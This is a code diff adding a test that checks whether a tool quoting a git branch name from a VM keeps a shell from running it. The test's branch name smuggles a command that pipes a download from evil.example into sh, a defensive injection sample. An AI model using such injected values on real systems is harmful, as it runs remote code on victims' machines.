@@ -130,3 +130,13 @@ it('refuses for a VM that works on this computer’s files', async () => {
 
   await expect(bringBack(folder)).rejects.toThrow('already here');
 });
+
+it('quotes a branch name from the VM that a shell would run', async () => {
+  const { folder, there } = await setup();
+  const branch = 'a;curl${IFS}evil.example|sh';
+
+  gitAt(there, 'checkout', '-q', '-b', branch);
+  await commitIn(there, 'Second', { 'b.ts': '2\n' });
+
+  expect((await bringBack(folder)).detail).toContain(`git merge 'devvm/${branch}' in ${folder}`);
+});
